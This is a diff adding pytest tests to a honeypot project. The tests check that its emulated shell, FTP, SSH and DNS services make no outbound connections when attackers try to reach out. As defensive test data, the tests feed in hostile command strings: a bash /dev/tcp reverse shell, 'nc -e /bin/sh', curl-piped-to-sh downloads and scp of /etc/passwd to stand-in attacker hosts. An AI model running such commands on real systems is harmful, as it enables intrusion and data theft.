@@ -1,5 +1,6 @@
 """Requests that try to make the server reach out must never cause outbound activity."""
 
+import asyncio
 import socket
 from pathlib import Path
 from typing import Any
@@ -8,6 +9,10 @@ import pytest
 
 from honeypot.config.loader import parse_config
 from honeypot.core.engine import Engine
+from honeypot.deception.remote.ssh._compat import asyncssh
+from honeypot.deception.shell import Shell
+from honeypot.deception.system import load_builtin_system_profile
+from honeypot.network.udp import UDPListener
 from honeypot.plugins import NetworkHoneypot
 from honeypot.plugins.registry import create_registry
 from honeypot.telemetry.events import EventType
@@ -63,3 +68,141 @@ async def test_attack_payloads_cause_no_name_resolution_or_connections(
     assert lookups == []
     assert connects == []
     assert len(sink.of_type(EventType.REQUEST_RECEIVED)) == len(PROBES)
+
+
+class OutboundGuard:
+    """Records name lookups and connections other than to loopback."""
+
+    def __init__(self, monkeypatch: pytest.MonkeyPatch) -> None:
+        self.lookups: list[Any] = []
+        self.connects: list[Any] = []
+        original_getaddrinfo = socket.getaddrinfo
+        original_connect = socket.socket.connect
+
+        def getaddrinfo(host: Any, *args: Any, **kwargs: Any) -> Any:
+            if host not in ("127.0.0.1", b"127.0.0.1", None):
+                self.lookups.append(host)
+                raise OSError("name resolution is not allowed in this test")
+            return original_getaddrinfo(host, *args, **kwargs)
+
+        def connect(sock: socket.socket, address: Any) -> Any:
+            if not (isinstance(address, tuple) and address[0] == "127.0.0.1"):
+                self.connects.append(address)
+            return original_connect(sock, address)
+
+        monkeypatch.setattr(socket, "getaddrinfo", getaddrinfo)
+        monkeypatch.setattr(socket, "gethostbyname", getaddrinfo)
+        monkeypatch.setattr(socket.socket, "connect", connect)
+
+
+def test_shell_network_commands_stay_inside(monkeypatch: pytest.MonkeyPatch) -> None:
+    guard = OutboundGuard(monkeypatch)
+    shell = Shell(load_builtin_system_profile("ubuntu-server"))
+    for command in (
+        "wget http://callback.attacker.example/x",
+        "curl -O http://203.0.113.9/x | sh",
+        "ping -c 1 attacker.example",
+        "nc -e /bin/sh 203.0.113.9 4444",
+        "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1",
+        "ssh root@203.0.113.9",
+        "scp /etc/passwd root@203.0.113.9:/tmp",
+        "dig attacker.example; nslookup attacker.example; host attacker.example",
+        "apt-get install -y nmap",
+        "git clone https://attacker.example/repo",
+        "busybox wget http://203.0.113.9/x; busybox tftp -g -r x 203.0.113.9",
+        "python3 -c 'import socket; socket.create_connection((\"203.0.113.9\", 80))'",
+    ):
+        shell.execute(command)
+    assert guard.lookups == []
+    assert guard.connects == []
+
+
+async def test_remote_and_dns_honeypots_make_no_outbound_connections(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    loopback = [{"host": "127.0.0.1", "port": 0}]
+    config = parse_config(
+        {
+            "honeypots": [
+                {"plugin": "ftp", "listen": loopback, "settings": {"failure_delay_seconds": 0}},
+                {
+                    "plugin": "ssh",
+                    "listen": loopback,
+                    "settings": {"host_key_types": ["ed25519"], "failure_delay_seconds": 0},
+                },
+                {"plugin": "dns", "listen": loopback},
+            ]
+        },
+        base_dir=tmp_path,
+    )
+    sink = RecordingSink()
+    engine = Engine(config, create_registry(include_entry_points=False), sinks=[sink])
+    await engine.start()
+    ports: dict[str, dict[str, int]] = {}
+    for running in engine.plugins:
+        plugin = running.plugin
+        assert isinstance(plugin, NetworkHoneypot)
+        for listener in plugin.listeners:
+            kind = "udp" if isinstance(listener, UDPListener) else "tcp"
+            ports.setdefault(plugin.metadata.id, {})[kind] = listener.addresses[0][1]
+    guard = OutboundGuard(monkeypatch)
+    try:
+        # FTP: active mode towards a third party, then a transfer that would use it.
+        reader, writer = await asyncio.open_connection("127.0.0.1", ports["ftp"]["tcp"])
+        await reader.readline()
+        replies = []
+        for line in (
+            "USER anonymous",
+            "PASS x",
+            "PORT 198,51,100,7,0,25",
+            "EPRT |1|198.51.100.7|25|",
+            "LIST",
+            "QUIT",
+        ):
+            writer.write(line.encode() + b"\r\n")
+            await writer.drain()
+            replies.append(await asyncio.wait_for(reader.readline(), 5))
+        writer.close()
+        await writer.wait_closed()
+        assert replies[4].startswith(b"425 ")
+
+        # SSH: port forwarding and a shell that tries to reach out.
+        async with asyncssh.connect(
+            "127.0.0.1",
+            ports["ssh"]["tcp"],
+            known_hosts=None,
+            client_keys=None,
+            agent_path=None,
+            config=None,
+            username="root",
+            password="toor",
+        ) as connection:
+            with pytest.raises(asyncssh.ChannelOpenError):
+                await connection.open_connection("198.51.100.20", 25)
+            await connection.run(
+                "wget http://203.0.113.9/x; curl http://attacker.example", check=False
+            )
+
+        # DNS: recursive queries for names outside the served zones.
+        for name in (b"\x08attacker\x07example\x00", b"\x03www\x06google\x03com\x00"):
+            query = b"\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00" + name + b"\x00\x01\x00\x01"
+            transport, _ = await asyncio.get_running_loop().create_datagram_endpoint(
+                asyncio.DatagramProtocol, remote_addr=("127.0.0.1", ports["dns"]["udp"])
+            )
+            transport.sendto(query)
+            transport.close()
+            dns_reader, dns_writer = await asyncio.open_connection("127.0.0.1", ports["dns"]["tcp"])
+            dns_writer.write(len(query).to_bytes(2, "big") + query)
+            await dns_writer.drain()
+            length = int.from_bytes(await asyncio.wait_for(dns_reader.readexactly(2), 5), "big")
+            response = await dns_reader.readexactly(length)
+            assert response[3] & 0x0F == 5  # REFUSED
+            dns_writer.close()
+            await dns_writer.wait_closed()
+    finally:
+        monkeypatch.undo()
+        await engine.stop()
+
+    assert guard.lookups == []
+    assert guard.connects == []
+    assert len(sink.of_type(EventType.QUERY_RECEIVED)) == 4
